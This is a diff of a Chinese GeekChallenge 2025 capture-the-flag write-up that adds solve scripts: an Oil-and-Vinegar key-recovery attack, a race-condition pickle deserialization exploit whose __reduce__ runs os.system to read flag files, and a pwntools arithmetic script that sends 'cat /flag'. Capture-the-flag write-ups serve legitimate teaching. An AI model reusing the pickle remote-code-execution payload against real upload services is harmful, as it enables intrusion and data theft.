+![GeekChallenge 原稿截图 141](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image139.png)
+
 
 ``` text
 SYC{this_is_new_gys_flag_oioioio}
@@ -998,15 +2247,258 @@ SYC{this_is_new_gys_flag_oioioio}
 
 ![GeekChallenge 原稿截图 143](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image141.png)
 
-![GeekChallenge 原稿截图 144](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image142.png)![GeekChallenge 原稿截图 145](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image143.png)![GeekChallenge 原稿截图 146](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image144.png)
 
-![GeekChallenge 原稿截图 147](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image145.png)![GeekChallenge 原稿截图 148](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image146.png)
+```python
+from sage.all import *
+from pwn import remote, context, log, process
+import socket
+import time
 
-![GeekChallenge 原稿截图 149](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image147.png)![GeekChallenge 原稿截图 150](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image148.png)
+HOST = 'geek.ctfplus.cn'
+PORT = 30172
+context.log_level = 'debug'
 
-![GeekChallenge 原稿截图 151](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image149.png)![GeekChallenge 原稿截图 152](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image150.png)
 
-![GeekChallenge 原稿截图 153](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image151.png)
+def solve():
+    start_time = time.time()
+    log.info('=== 开始攻击 ===')
+    try:
+        log.info(f'尝试连接到 {HOST}:{PORT}')
+        io = remote(HOST, PORT)
+        log.success('连接成功！')
+    except Exception as e:
+        print(f'[-] Connection failed: {e}')
+        return
+
+    try:
+        log.info('步骤1: 读取初始参数...')
+        line = io.recvline().strip().decode()
+        log.debug(f'接收到的参数行: {line}')
+        if not line:
+            log.error('Received empty parameters.')
+            return
+        parts = line.split()
+        if len(parts) != 4:
+            log.error(f'Unexpected parameter format: {line}')
+            return
+        q, n, m, beta = map(int, parts)
+        log.info(f'解析参数: q={q}, n={n}, m={m}, beta={beta}')
+        F = GF(q)
+        log.debug(f'创建有限域 GF({q})')
+
+        log.info('步骤2: 读取公钥矩阵...')
+        pans = []
+        for i in range(m):
+            header = io.recvline().strip().decode()
+            log.debug(f'读取 {header}')
+            rows = []
+            for j in range(n):
+                line_data = io.recvline().strip().decode()
+                rows.append(list(map(int, line_data.split())))
+                if j % 10 == 0:
+                    log.debug(f'PAN {i}: 已读取 {j+1}/{n} 行')
+            pan_matrix = Matrix(F, n, n, rows)
+            pans.append(pan_matrix)
+            log.debug(f'PAN {i} 矩阵构建完成，形状: {pan_matrix.dimensions()}')
+        log.success(f'成功加载 {len(pans)} 个公钥矩阵')
+
+        log.info('步骤3: 读取混合向量...')
+        line = io.recvline().strip().decode()
+        log.debug(f'混合向量头部: {line}')
+        if 'CHOPPED' not in line:
+            log.error('Protocol mismatch: expected CHOPPED')
+            return
+        num_mixed = int(line.split()[1])
+        log.info(f'需要读取 {num_mixed} 个混合向量')
+        mixed_vecs = []
+        for i in range(num_mixed):
+            if i % 100 == 0:
+                log.debug(f'已读取 {i}/{num_mixed} 个混合向量')
+            v_data = io.recvline().strip().split()
+            v = list(map(int, v_data))
+            mixed_vecs.append(vector(F, v))
+        log.success(f'成功加载 {len(mixed_vecs)} 个混合向量')
+
+        log.info('步骤4: 读取目标向量...')
+        flavor_header = io.recvline().strip().decode()
+        log.debug(f'目标向量头部: {flavor_header}')
+        target_data = io.recvline().strip().split()
+        target_flavor = list(map(int, target_data))
+        log.info(f'目标向量: {target_flavor[:5]}... (共 {len(target_flavor)} 个元素)')
+        serve_line = io.recvline().strip().decode()
+        log.debug(f'等待输入标记: {serve_line}')
+
+        attack_start = time.time()
+        log.info('=== 开始核心攻击算法 ===')
+        log.info('步骤1: 识别泄漏的油向量...')
+        found_oil = []
+        P0 = pans[0]
+        P1 = pans[1] if m > 1 else pans[0]
+        log.debug('使用前两个矩阵进行快速筛选')
+        check_count = 0
+        for i, v in enumerate(mixed_vecs):
+            if i % 500 == 0:
+                log.debug(f'检查油向量进度: {i}/{len(mixed_vecs)}')
+            if (v * P0 * v) == 0:
+                if (v * P1 * v) == 0:
+                    is_oil = True
+                    for k in range(2, min(m, 10)):
+                        if (v * pans[k] * v) != 0:
+                            is_oil = False
+                            break
+                    if is_oil:
+                        found_oil.append(v)
+                        log.debug(f'在索引 {i} 找到油向量，当前总数: {len(found_oil)}')
+                        if len(found_oil) >= m * 2:
+                            log.info('已找到足够多的油向量，提前停止搜索')
+                            break
+            check_count = i + 1
+        log.success(f'检查了 {check_count} 个向量，找到 {len(found_oil)} 个油向量')
+        if len(found_oil) == 0:
+            log.error('没有找到任何油向量！退出。')
+            return
+
+        log.info('步骤2: 计算交集核 K...')
+        constraints = []
+        log.info(f'为 {len(found_oil)} 个油向量和 {len(pans)} 个矩阵生成约束...')
+        constraint_count = 0
+        for o_idx, o in enumerate(found_oil):
+            if o_idx % 10 == 0:
+                log.debug(f'处理油向量 {o_idx}/{len(found_oil)}')
+            for p_idx, P in enumerate(pans):
+                row = o * P
+                constraints.append(row)
+                constraint_count += 1
+        log.debug(f'生成了 {constraint_count} 个约束条件')
+        log.info('构建约束矩阵...')
+        M_constraints = Matrix(F, constraints)
+        log.debug(f'约束矩阵维度: {M_constraints.dimensions()}')
+        log.info('计算右核...')
+        K = M_constraints.right_kernel()
+        log.info(f'K 的维度: {K.dimension()}')
+        if K.dimension() == 0:
+            log.error('K 维度为 0，出现问题。')
+            return
+        B_K = K.basis_matrix()
+        log.debug(f'基矩阵维度: {B_K.dimensions()}')
+
+        log.info('步骤3: 缩减公钥并恢复完整油空间...')
+        log.info('投影公钥矩阵到 K 空间...')
+        reduced_pans = []
+        for i, P in enumerate(pans):
+            reduced_P = B_K * P * B_K.transpose()
+            reduced_pans.append(reduced_P)
+            log.debug(f'缩减矩阵 {i} 完成，新维度: {reduced_P.dimensions()}')
+        log.info('恢复油空间...')
+        full_oil_space = VectorSpace(F, n).subspace(found_oil)
+        log.info(f'初始油空间维度: {full_oil_space.dimension()}')
+        log.info('通过核空间扩展油空间...')
+        for idx, Q in enumerate(reduced_pans):
+            log.debug(f'处理缩减矩阵 {idx}...')
+            kern_local = Q.right_kernel()
+            log.debug(f'矩阵 {idx} 的核维度: {kern_local.dimension()}')
+            new_vectors = 0
+            for v_local in kern_local.basis():
+                v_global = v_local * B_K
+                if v_global not in full_oil_space:
+                    full_oil_space += VectorSpace(F, n).subspace([v_global])
+                    new_vectors += 1
+            if new_vectors > 0:
+                log.debug(f'从矩阵 {idx} 添加了 {new_vectors} 个新向量，当前油空间维度: {full_oil_space.dimension()}')
+            if full_oil_space.dimension() == m:
+                log.success(f'完全恢复油空间！维度: {m}')
+                break
+            elif full_oil_space.dimension() > m:
+                log.warning(f'油空间维度超过预期: {full_oil_space.dimension()} > {m}')
+        log.info(f'最终恢复的油空间维度: {full_oil_space.dimension()}')
+        if full_oil_space.dimension() < m:
+            log.warning('无法恢复完整的油空间，尝试使用部分空间继续...')
+        B_oil = full_oil_space.basis_matrix()
+        log.debug(f'油空间基矩阵维度: {B_oil.dimensions()}')
+
+        log.info('步骤4: 使用线性化求解...')
+        max_attempts = 20
+        log.info(f'最多尝试 {max_attempts} 次求解')
+        for attempt in range(max_attempts):
+            log.debug(f'尝试 #{attempt + 1}')
+            v_fixed = vector(F, [F.random_element() for _ in range(n)])
+            log.debug('生成随机固定向量完成')
+            sys_rows = []
+            sys_vals = []
+            for k in range(m):
+                P = pans[k]
+                target = target_flavor[k]
+                val = target - (v_fixed * P * v_fixed)
+                row = 2 * v_fixed * P * B_oil.transpose()
+                sys_rows.append(row)
+                sys_vals.append(val)
+            Mat_sys = Matrix(F, sys_rows)
+            Vec_vals = vector(F, sys_vals)
+            log.debug(f'线性系统矩阵维度: {Mat_sys.dimensions()}')
+            try:
+                log.debug('求解线性系统...')
+                x_sol = Mat_sys.solve_right(Vec_vals)
+                log.debug('线性系统求解成功')
+                dish = v_fixed + x_sol * B_oil
+                log.success(f'在第 {attempt+1} 次尝试中成功构造解！')
+
+                log.info('验证解的正确性...')
+                is_valid = True
+                failed_indices = []
+                for k in range(m):
+                    actual = dish * pans[k] * dish
+                    expected = target_flavor[k]
+                    if actual != expected:
+                        is_valid = False
+                        failed_indices.append((k, actual, expected))
+                        if len(failed_indices) > 3:
+                            break
+                if is_valid:
+                    log.success('验证成功！发送解到服务器...')
+                    payload = ' '.join(map(str, dish))
+                    io.sendline(payload.encode())
+                    log.info('已发送解，等待服务器响应...')
+                    total_time = time.time() - start_time
+                    log.success(f'攻击完成！总用时: {total_time:.2f} 秒')
+                    io.interactive()
+                    return
+                else:
+                    log.warning(f'验证失败，错误索引: {failed_indices[:3]}...')
+                    continue
+            except ValueError as e:
+                log.debug(f'线性系统求解失败: {e}')
+                continue
+            except Exception as e:
+                log.error(f'求解过程中出现意外错误: {e}')
+                continue
+        log.error(f'在 {max_attempts} 次尝试后仍未找到有效解')
+    except Exception as e:
+        log.error(f'攻击过程中出现错误: {e}')
+        import traceback
+        traceback.print_exc()
+    finally:
+        io.close()
+        log.info('连接已关闭')
+
+
+if __name__ == '__main__':
+    solve()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image142.png" alt="GeekChallenge 原稿截图 144">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image145.png" alt="GeekChallenge 原稿截图 147">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image146.png" alt="GeekChallenge 原稿截图 148">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image147.png" alt="GeekChallenge 原稿截图 149">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image148.png" alt="GeekChallenge 原稿截图 150">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image149.png" alt="GeekChallenge 原稿截图 151">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image150.png" alt="GeekChallenge 原稿截图 152">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image151.png" alt="GeekChallenge 原稿截图 153">
+</details>
+
+![GeekChallenge 原稿截图 145](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image143.png)![GeekChallenge 原稿截图 146](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image144.png)
+
 
 ``` text
 SYC{H31l_Chef_MVP_u_recOvereD_7he_tRue_OIL_sp@ce!}
@@ -1046,11 +2538,183 @@ SYC{Go0d_SVG_worK}
 
 ![GeekChallenge 原稿截图 155](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image153.png)
 
-![GeekChallenge 原稿截图 156](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image154.png)![GeekChallenge 原稿截图 157](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image155.png)![GeekChallenge 原稿截图 158](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image156.png)
 
-![GeekChallenge 原稿截图 159](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image157.png)![GeekChallenge 原稿截图 160](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image158.png)
+```python
+import os
+import pickle
+import threading
+import time
+import requests
+import sys
 
-做题时得到的flag是**SYC{EvilScre@m_019aafb29aa674fda42e1a85fd61c88f}**![GeekChallenge 原稿截图 161](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image159.png)
+TARGET_URL = 'http://019abe87-e266-7548-ba23-469cbcadba5b.geek.ctfplus.cn:80'
+CMD = (
+    "find / -name '*flag*' -type f 2>/dev/null > /app/static/search.txt; "
+    "cat /flag 2>/dev/null > /app/static/out1.txt; "
+    "cat /flag.txt 2>/dev/null > /app/static/out2.txt; "
+    "cat /home/flag 2>/dev/null > /app/static/out3.txt; "
+    "cat /home/flag.txt 2>/dev/null > /app/static/out4.txt; "
+    "cat /app/flag 2>/dev/null > /app/static/out5.txt; "
+    "cat /app/flag.txt 2>/dev/null > /app/static/out6.txt; "
+    "env | grep -i flag > /app/static/env_flag.txt; "
+)
+counter_lock = threading.Lock()
+req_count = 0
+
+
+def log_status():
+    while True:
+        time.sleep(1)
+        with counter_lock:
+            sys.stdout.write(f'\r[*] Requests sent: {req_count} | Running race condition...')
+            sys.stdout.flush()
+
+
+class Malicious:
+    def __reduce__(self):
+        return (os.system, (CMD,))
+
+
+evil_data = pickle.dumps(Malicious())
+safe_data = b'\x80\x04}\x94.'
+
+
+def do_upload(session, data, name):
+    global req_count
+    try:
+        files = {'model_file': (name, data)}
+        session.post(f'{TARGET_URL}/model/upload', files=files, timeout=1)
+        with counter_lock:
+            req_count += 1
+    except:
+        pass
+
+
+def do_predict(session):
+    global req_count
+    try:
+        res = session.get(f'{TARGET_URL}/model/predict', params={'text': 'test'}, timeout=1)
+        with counter_lock:
+            req_count += 1
+        if res.status_code == 500:
+            return True
+    except:
+        pass
+    return False
+
+
+def worker_safe(session, event):
+    while not event.is_set():
+        do_upload(session, safe_data, 'safe.pkl')
+
+
+def worker_evil(session, event):
+    while not event.is_set():
+        do_upload(session, evil_data, 'evil.pkl')
+
+
+def worker_predict(session, event):
+    while not event.is_set():
+        if do_predict(session):
+            pass
+
+
+def check_flag(event):
+    targets = [
+        'search.txt', 'out1.txt', 'out2.txt', 'out3.txt', 'out4.txt',
+        'out5.txt', 'out6.txt', 'env_flag.txt', 'success.txt',
+        'app_dir.txt', 'root_dir.txt',
+    ]
+    found_files = []
+    while not event.is_set():
+        for t in targets:
+            if t in found_files:
+                continue
+            try:
+                url = f'{TARGET_URL}/static/{t}'
+                r = requests.get(url, timeout=1)
+                if r.status_code == 200:
+                    content = r.text.strip()
+                    print(f'\n\n[+] Found file: {t}')
+                    print(f'[+] Content: {content}')
+                    found_files.append(t)
+                    if 'SYC{' in content:
+                        print('\n' + '!'*50)
+                        print('[+] FLAG FOUND!')
+                        print(content)
+                        print('!'*50)
+                        event.set()
+                        return
+            except:
+                pass
+        time.sleep(2)
+
+
+def main():
+    print(f'[*] Target: {TARGET_URL}')
+    s = requests.Session()
+    try:
+        s.get(TARGET_URL)
+        print(f'[*] Session ID: {s.cookies.get_dict()}')
+    except Exception as e:
+        print(f'[-] Error connecting to target: {e}')
+        return
+    event = threading.Event()
+    threading.Thread(target=log_status, daemon=True).start()
+    threading.Thread(target=check_flag, args=(event,), daemon=True).start()
+    threads = []
+    threads.append(threading.Thread(target=worker_safe, args=(s, event)))
+    threads.append(threading.Thread(target=worker_evil, args=(s, event)))
+    print('[*] Launching 20 predictor threads...')
+    for _ in range(20):
+        t = threading.Thread(target=worker_predict, args=(s, event))
+        threads.append(t)
+    for t in threads:
+        t.daemon = True
+        t.start()
+    try:
+        while not event.is_set():
+            time.sleep(1)
+    except KeyboardInterrupt:
+        print('\n[*] Stopping...')
+        event.set()
+
+
+if __name__ == '__main__':
+    main()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image154.png" alt="GeekChallenge 原稿截图 156">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image157.png" alt="GeekChallenge 原稿截图 159">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image158.png" alt="GeekChallenge 原稿截图 160">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image159.png" alt="GeekChallenge 原稿截图 161">
+</details>
+
+
+双 payload 策略：第一个包含 `os.system` 调用，会被审计拒绝；第二个是只含基础 opcode 的字典，可以通过审计。
+
+```python
+class Malicious:
+    def __reduce__(self):
+        return (os.system, (CMD,))
+```
+
+```python
+b'\x80\x04}\x94.'  # 字典
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image155.png" alt="GeekChallenge 原稿截图 157">
+</details>
+
+![GeekChallenge 原稿截图 158](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image156.png)
+
+
+做题时得到的flag是**SYC{EvilScre@m_019aafb29aa674fda42e1a85fd61c88f}**
+
 
 ## Pwn
 
@@ -1066,7 +2730,40 @@ SYC{Go0d_SVG_worK}
 
 这题想多了……一开始在尝试一些基础漏洞，比如整数溢出，格式化字符串漏洞……
 
-![GeekChallenge 原稿截图 162](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image160.png)后来没看见啥问题，就脚本解决了……（你不会真想在20秒内口算50题吧？）
+
+```python
+from pwn import *
+
+p = remote('geek.ctfplus.cn', 32626)
+p.recvuntil(b'Press any key to start...')
+p.sendline(b'')
+
+for i in range(50):
+    line = p.recvuntil(b'= ').decode()
+    print(f'Problem {i+1}: {line}')
+    parts = line.split('*')
+    num1 = int(parts[0].split()[-1])
+    num2 = int(parts[1].split('=')[0].strip())
+    correct = num1 * num2
+    p.sendline(str(correct).encode())
+    result = p.recvline()
+    print(f'Result: {result}')
+
+p.sendline(b'cat /flag')
+print(p.recvline())
+p.sendline(b'ls')
+print(p.recvline())
+p.sendline(b'pwd')
+print(p.recvline())
+p.close()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image160.png" alt="GeekChallenge 原稿截图 162">
+</details>
+
+后来没看见啥问题，就脚本解决了……（你不会真想在20秒内口算50题吧？）
 
 ``` text
 SYC{m4th-15s0-435y-019a3524172a74fb964c677d03a48c43}
